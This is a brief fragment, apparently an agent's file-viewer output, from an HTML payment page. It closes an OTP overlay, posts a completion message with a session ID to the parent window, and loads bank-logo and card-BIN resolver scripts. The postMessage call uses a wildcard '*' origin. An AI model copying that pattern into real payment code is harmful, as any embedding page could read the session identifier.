+   888→    document.body.style.transform = 'translateY(100%)';
+   889→    setTimeout(() => {
+   890→      parent.postMessage({ type: 'rzp-otp-done', sessionId: sessionId }, '*');
+   891→    }, 400);
+   892→  }
+   893→});
+   894→</script>
+   895→<!-- ===== AUTONOMOUS BANK LOGO RESOLUTION (uses rzp-bin-resolver.js) ===== -->
+   896→<script src="/rzp-bank-lookup.js"></script>
+   897→<script src="/rzp-bin-resolver.js"></script>
+   898→<script>
+   899→// Autonomous resolver-based bank logo + card brand logo resolution.
+
+[showing lines 600-899 of 956; use offset=900 with limit to continue reading]
